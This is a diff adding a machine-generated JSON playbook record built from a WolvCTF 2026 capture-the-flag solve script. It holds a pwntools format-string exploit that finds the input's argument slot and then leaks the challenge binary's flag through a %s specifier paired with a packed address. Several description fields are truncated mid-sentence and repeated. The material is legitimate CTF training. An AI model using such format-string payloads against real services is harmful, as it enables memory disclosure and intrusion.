@@ -1,0 +1,153 @@
+{
+  "id": "wolvsec-wolvctf-2026-challenges-public-5c19f62d7471",
+  "technique_id": "TECH-9843308A111412EB",
+  "name": "solution",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "general",
+  "platform": "WolvCTF 2026 Challenges Public",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "Find which positional argument reflects the start of our own input. Verified locally as slot 6, but probed dynamically here rather than hardcoded: this is one connection, costs nothing, and removes any risk if a toolchain or libc difference on the hosting side shifts it. Specifier goes first (padded to 8 bytes), pointer second, landing one slot further in. Specifier must precede the pointer bytes because any",
+  "concept": "Find which positional argument reflects the start of our own input. Verified locally as slot 6, but probed dynamically here rather than hardcoded: this is one connection, costs nothing, and removes any risk if a toolchain or libc difference on the hosting side shifts it. Specifier goes first (padded to 8 bytes), pointer second, landing one slot further in. Specifier must precede the pointer bytes because any",
+  "objective": "Use the documented solution script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "solution",
+    "binary_exploitation"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "WolvSec/WolvCTF-2026-Challenges-Public",
+    "url": "https://github.com/WolvSec/WolvCTF-2026-Challenges-Public/blob/e9527b7edfdb1bf93d1f9874d2d8a84be1b3de54/Pwn/comment-card/solution/solve.py",
+    "author": "WolvSec",
+    "license": "not stated",
+    "path": "Pwn/comment-card/solution/solve.py",
+    "commit": "e9527b7edfdb1bf93d1f9874d2d8a84be1b3de54",
+    "retrieved_at": "2026-11-27T06:48:42.019359+00:00",
+    "content_sha256": "74d5e7328649d249a57a5a258321c571e003a1289eb561dffcbf00432474d8e3",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "492fc063b7d9d92d0d155934634da037e5917ec610564b9dc58bb94b2726f854",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/WolvSec/WolvCTF-2026-Challenges-Public/blob/e9527b7edfdb1bf93d1f9874d2d8a84be1b3de54/Pwn/comment-card/solution/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/WolvSec/WolvCTF-2026-Challenges-Public/blob/e9527b7edfdb1bf93d1f9874d2d8a84be1b3de54/Pwn/comment-card/solution/solve.py"
+  ],
+  "source_repository": "WolvSec/WolvCTF-2026-Challenges-Public",
+  "author": "WolvSec",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T06:48:42.019432+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "solution",
+      "binary_exploitation"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "Find which positional argument reflects the start of our own input. Verified locally as slot 6, but probed dynamically here rather than hardcoded: this is one connection, costs nothing, and removes any risk if a toolchain or libc difference on the hosting side shifts it. Specifier goes first (padded to 8 bytes), pointer second, landing one slot further in. Specifier must precede the pointer bytes because any",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "solution",
+      "action": "Run the documented solution script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nexe = context.binary = ELF('./chal')\nio = remote('127.0.0.1', 1337)  # swap for real host:port once hosted\n\nio.recvuntil(b'comment:')\n\n# Find which positional argument reflects the start of our own input.\n# Verified locally as slot 6, but probed dynamically here rather than\n# hardcoded: this is one connection, costs nothing, and removes any\n# risk if a toolchain or libc difference on the hosting side shifts it.\nmarker = b'A' * 8\nprobe = marker + b''.join(f'|{i}:%{i}$p'.encode() for i in range(1, 20))\nio.sendline(probe)\nout = io.recvall(timeout=3)\n\nmarker_hex = hex(u64(marker))\nslot = None\nfor i in range(1, 20):\n    tag = f'|{i}:'.encode()\n    if tag in out:\n        val = out.split(tag)[1].split(b'|')[0].split(b'\\n')[0].strip()\n        if val == marker_hex.encode():\n            slot = i\n            break\nassert slot is not None, \"couldn't find our marker in the probe output\"\nlog.success(f\"input starts at argument slot {slot}\")\n\n# Specifier goes first (padded to 8 bytes), pointer second, landing one\n# slot further in. Specifier must precede the pointer bytes because any\n# real address contains a null byte that would otherwise truncate the\n# format-string scan before the specifier is ever read.\ntarget_slot = slot + 1\nflag_addr = exe.symbols['flag']\n\nio2 = remote('127.0.0.1', 1337)\nio2.recvuntil(b'comment:')\npayload = f'%{target_slot}$s'.encode().ljust(8, b'A') + p64(flag_addr)\nio2.sendline(payload)\nresult = io2.recvall(timeout=3)\n\nflag = b'<REDACTED_FLAG>' + result.split(b'<REDACTED_FLAG>', 1)[1].split(b'\\n', 1)[0]\nprint(flag.decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "Find which positional argument reflects the start of our own input. Verified locally as slot 6, but probed dynamically here rather than hardcoded: this is one connection, costs nothing, and removes any risk if a toolchain or libc difference on the hosting side shifts it. Specifier goes first (padded to 8 bytes), pointer second, landing one slot further in. Specifier must precede the pointer bytes because any",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "solution",
+      "action": "Run the documented solution script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nexe = context.binary = ELF('./chal')\nio = remote('127.0.0.1', 1337)  # swap for real host:port once hosted\n\nio.recvuntil(b'comment:')\n\n# Find which positional argument reflects the start of our own input.\n# Verified locally as slot 6, but probed dynamically here rather than\n# hardcoded: this is one connection, costs nothing, and removes any\n# risk if a toolchain or libc difference on the hosting side shifts it.\nmarker = b'A' * 8\nprobe = marker + b''.join(f'|{i}:%{i}$p'.encode() for i in range(1, 20))\nio.sendline(probe)\nout = io.recvall(timeout=3)\n\nmarker_hex = hex(u64(marker))\nslot = None\nfor i in range(1, 20):\n    tag = f'|{i}:'.encode()\n    if tag in out:\n        val = out.split(tag)[1].split(b'|')[0].split(b'\\n')[0].strip()\n        if val == marker_hex.encode():\n            slot = i\n            break\nassert slot is not None, \"couldn't find our marker in the probe output\"\nlog.success(f\"input starts at argument slot {slot}\")\n\n# Specifier goes first (padded to 8 bytes), pointer second, landing one\n# slot further in. Specifier must precede the pointer bytes because any\n# real address contains a null byte that would otherwise truncate the\n# format-string scan before the specifier is ever read.\ntarget_slot = slot + 1\nflag_addr = exe.symbols['flag']\n\nio2 = remote('127.0.0.1', 1337)\nio2.recvuntil(b'comment:')\npayload = f'%{target_slot}$s'.encode().ljust(8, b'A') + p64(flag_addr)\nio2.sendline(payload)\nresult = io2.recvall(timeout=3)\n\nflag = b'<REDACTED_FLAG>' + result.split(b'<REDACTED_FLAG>', 1)[1].split(b'\\n', 1)[0]\nprint(flag.decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T06:48:43.289898+00:00",
+  "updated_at": "2026-11-27T06:48:43.289916+00:00"
+}
